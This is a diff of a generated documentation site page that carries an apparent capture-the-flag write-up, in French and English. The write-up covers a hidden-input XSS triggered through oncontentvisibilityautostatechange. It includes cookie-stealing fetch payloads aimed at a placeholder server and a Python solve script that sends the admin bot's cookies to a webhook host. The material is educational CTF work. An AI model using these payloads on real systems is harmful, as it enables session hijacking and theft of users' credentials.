@@ -24,7 +24,7 @@
       
       
       <link rel="icon" href="../../../../assets/images/favicon.png">
-      <meta name="generator" content="mkdocs-1.6.1, mkdocs-material-9.7.6">
+      <meta name="generator" content="mkdocs-1.6.1, mkdocs-material-9.8.2">
     
   <meta name="google-site-verification" content="VJf1OaBakvOCvOoJL6YNOuUg8M537Tc9NwpooNISmwA" />
 
@@ -34,10 +34,10 @@
       
     
     
-      <link rel="stylesheet" href="../../../../assets/stylesheets/main.484c7ddc.min.css">
+      <link rel="stylesheet" href="../../../../assets/stylesheets/main.57a0d79d.min.css">
       
         
-        <link rel="stylesheet" href="../../../../assets/stylesheets/palette.ab4e12ef.min.css">
+        <link rel="stylesheet" href="../../../../assets/stylesheets/palette.fb2fffe2.min.css">
       
       
   
@@ -3906,21 +3906,21 @@
 <p>Le filtrage est partiel et laisse supposer un XSS contournable sans balises HTML.</p>
 <h3 id="hidden-xss">Hidden XSS</h3>
 <p>Mais l'injection dans un tag caché empêche des évènements classique comme <code>onmouseover</code> ou <code>onfocus</code> de déclencher la XSS :</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">onfocus</span><span class="o">=</span><span class="s">alert(1337)</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">onfocus</span><span class="o">=</span><span class="s">alert(1337)</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p>Heureusement pour nous il existe tout de même <a href="https://medium.com/@chor4o/exploring-an-xss-vulnerability-in-a-hidden-parameter-099f8916cb9a">des attributs HTML qui peuvent s'exécuter automatiquement dans ce contexte</a> ! C'est le cas du couple d'attribut <code>oncontentvisibilityautostatechange</code> et <code>style="content-visibility:auto"</code>.</p>
 <p>On peut notamment injecter cette charge :
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>&quot; oncontentvisibilityautostatechange=alert(1337) style=&quot;content-visibility:auto
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>" oncontentvisibilityautostatechange=alert(1337) style="content-visibility:auto
 </code></pre></div></td></tr></table></div></p>
 <p>Ce qui nous donne l'URL suivante :
 <div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>/inventory?warehouse=%22%20oncontentvisibilityautostatechange%3dalert(1337)%20style%3d%22content-visibility%3aauto
 </code></pre></div></td></tr></table></div></p>
 <p>Et on obtient alors dans le contenu de la page :</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">alert(1337)</span> <span class="na">style</span><span class="o">=</span><span class="s">&quot;content-visibility:auto</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">alert(1337)</span> <span class="na">style</span><span class="o">=</span><span class="s">"content-visibility:auto</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p><img alt="alert déclenché !" src="img/alert.png" /></p>
 <p>Et on a notre XSS ! Plus qu'à exfiltrer les cookies de l'administrateur en modifiant le JS dans l'attribut <code>oncontentvisibilityautostatechange</code> pour obtenir le contenu suivant :</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">fetch(&quot;https://monserveur/?c=&quot;+document.cookie)</span> <span class="na">style</span><span class="o">=</span><span class="s">&quot;content-visibility:auto</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">fetch("https://monserveur/?c="+document.cookie)</span> <span class="na">style</span><span class="o">=</span><span class="s">"content-visibility:auto</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p>On forge ensuite l'URL malveillante et on l'envoi à l'administrateur via la page <code>/report</code>.</p>
 <p>Une fois que le bot admin visite l'URL fournie, ses cookies (contenant le flag) sont envoyés à notre serveur.</p>
@@ -3944,7 +3944,7 @@
 <p>The filtering is therefore partial and suggests that an XSS might still be possible <strong>without using HTML tags</strong>.</p>
 <h3 id="hidden-xss_1">Hidden XSS</h3>
 <p>However, the injection occurs inside a hidden input field, which prevents classic event handlers like <code>onmouseover</code> or <code>onfocus</code> from triggering the XSS:</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">onfocus</span><span class="o">=</span><span class="s">alert(1337)</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">onfocus</span><span class="o">=</span><span class="s">alert(1337)</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p>Since the element is hidden, these events will never fire.</p>
 <p>Fortunately, there are still <a href="https://medium.com/@chor4o/exploring-an-xss-vulnerability-in-a-hidden-parameter-099f8916cb9a">HTML attributes that can execute automatically in this context</a>!</p>
@@ -3955,18 +3955,18 @@
 </ul>
 <p>allows JavaScript execution without user interaction.</p>
 <p>We can inject the following payload:</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>&quot; oncontentvisibilityautostatechange=alert(1337) style=&quot;content-visibility:auto
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>" oncontentvisibilityautostatechange=alert(1337) style="content-visibility:auto
 </code></pre></div></td></tr></table></div>
 <p>Which gives the following URL:</p>
 <div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code>/inventory?warehouse=%22%20oncontentvisibilityautostatechange%3dalert(1337)%20style%3d%22content-visibility%3aauto
 </code></pre></div></td></tr></table></div>
 <p>This results in the following HTML being rendered:</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">alert(1337)</span> <span class="na">style</span><span class="o">=</span><span class="s">&quot;content-visibility:auto</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">alert(1337)</span> <span class="na">style</span><span class="o">=</span><span class="s">"content-visibility:auto</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p><img alt="alert triggered !" src="img/alert.png" /></p>
 <p>And we now have a working XSS!</p>
 <p>All that remains is to exfiltrate the administrator's cookies by modifying the JavaScript inside the <code>oncontentvisibilityautostatechange</code> attribute:</p>
-<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;hidden&quot;</span> <span class="na">name</span><span class="o">=</span><span class="s">&quot;warehouse&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;&quot;</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">fetch(&quot;https://myserver/?c=&quot;+document.cookie)</span> <span class="na">style</span><span class="o">=</span><span class="s">&quot;content-visibility:auto</span><span class="p">&gt;</span>
+<div class="highlight"><table class="highlighttable"><tr><th colspan="2" class="filename"><span class="filename">HTML</span></th></tr><tr><td class="linenos"><div class="linenodiv"><pre><span></span><span class="normal">1</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"hidden"</span> <span class="na">name</span><span class="o">=</span><span class="s">"warehouse"</span> <span class="na">value</span><span class="o">=</span><span class="s">""</span> <span class="na">oncontentvisibilityautostatechange</span><span class="o">=</span><span class="s">fetch("https://myserver/?c="+document.cookie)</span> <span class="na">style</span><span class="o">=</span><span class="s">"content-visibility:auto</span><span class="p">&gt;</span>
 </code></pre></div></td></tr></table></div>
 <p>Finally, we craft the malicious URL and submit it to the administrator via the <code>/report</code> page.</p>
 <p>Once the admin bot visits the page, the cookies (containing the flag) are sent to our server.</p>
@@ -3988,15 +3988,15 @@
 <span class="normal">13</span></pre></div></td><td class="code"><div><pre><span></span><code><span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
 <span class="kn">import</span><span class="w"> </span><span class="nn">urllib.parse</span>
 
-<span class="n">BASE_URL</span> <span class="o">=</span> <span class="s2">&quot;http://127.0.0.1:5000&quot;</span>
-<span class="n">HOOK</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote_plus</span><span class="p">(</span><span class="s2">&quot;https://6b6fcc5f1869ffc9.free.beeceptor.com/?c=&quot;</span><span class="p">)</span>
+<span class="n">BASE_URL</span> <span class="o">=</span> <span class="s2">"http://127.0.0.1:5000"</span>
+<span class="n">HOOK</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote_plus</span><span class="p">(</span><span class="s2">"https://6b6fcc5f1869ffc9.free.beeceptor.com/?c="</span><span class="p">)</span>
 
 <span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
-    <span class="n">report_url</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;</span><span class="si">{</span><span class="n">BASE_URL</span><span class="si">}</span><span class="s2">/report&quot;</span>
-    <span class="n">payload</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">&#39;</span><span class="si">{</span><span class="n">BASE_URL</span><span class="si">}</span><span class="s1">/inventory?warehouse=%22+oncontentvisibilityautostatechange%3dfetch(%22</span><span class="si">{</span><span class="n">HOOK</span><span class="si">}</span><span class="s1">%22%2bdocument.cookie)+style%3d%22content-visibility%3aauto&#39;</span>
-    <span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">report_url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;url&quot;</span><span class="p">:</span> <span class="n">payload</span><span class="p">})</span>
+    <span class="n">report_url</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">"</span><span class="si">{</span><span class="n">BASE_URL</span><span class="si">}</span><span class="s2">/report"</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="sa">f</span><span class="s1">'</span><span class="si">{</span><span class="n">BASE_URL</span><span class="si">}</span><span class="s1">/inventory?warehouse=%22+oncontentvisibilityautostatechange%3dfetch(%22</span><span class="si">{</span><span class="n">HOOK</span><span class="si">}</span><span class="s1">%22%2bdocument.cookie)+style%3d%22content-visibility%3aauto'</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">report_url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">"url"</span><span class="p">:</span> <span class="n">payload</span><span class="p">})</span>
 
-<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">&#39;__main__&#39;</span><span class="p">:</span>
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s1">'__main__'</span><span class="p">:</span>
     <span class="n">main</span><span class="p">()</span>
 </code></pre></div></td></tr></table></div>
 <h2 id="flag">Flag</h2>
@@ -4115,10 +4115,10 @@
     
       
       
-      <script id="__config" type="application/json">{"annotate": null, "base": "../../../..", "features": ["navigation.tabs", "navigation.tabs.sticky", "navigation.indexes", "navigation.top", "content.code.copy"], "search": "../../../../assets/javascripts/workers/search.2c215733.min.js", "tags": null, "translations": {"clipboard.copied": "Copied to clipboard", "clipboard.copy": "Copy to clipboard", "search.result.more.one": "1 more on this page", "search.result.more.other": "# more on this page", "search.result.none": "No matching documents", "search.result.one": "1 matching document", "search.result.other": "# matching documents", "search.result.placeholder": "Type to start searching", "search.result.term.missing": "Missing", "select.version": "Select version"}, "version": null}</script>
+      <script id="__config" type="application/json">{"annotate": null, "base": "../../../..", "features": ["navigation.tabs", "navigation.tabs.sticky", "navigation.indexes", "navigation.top", "content.code.copy"], "search": "../../../../assets/javascripts/workers/search.a7633da7.min.js", "tags": null, "translations": {"clipboard.copied": "Copied to clipboard", "clipboard.copy": "Copy to clipboard", "search.result.more.one": "1 more on this page", "search.result.more.other": "# more on this page", "search.result.none": "No matching documents", "search.result.one": "1 matching document", "search.result.other": "# matching documents", "search.result.placeholder": "Type to start searching", "search.result.term.missing": "Missing", "select.version": "Select version"}, "version": null}</script>
     
     
-      <script src="../../../../assets/javascripts/bundle.79ae519e.min.js"></script>
+      <script src="../../../../assets/javascripts/bundle.a5f9d56c.min.js"></script>
       
     
   </body>
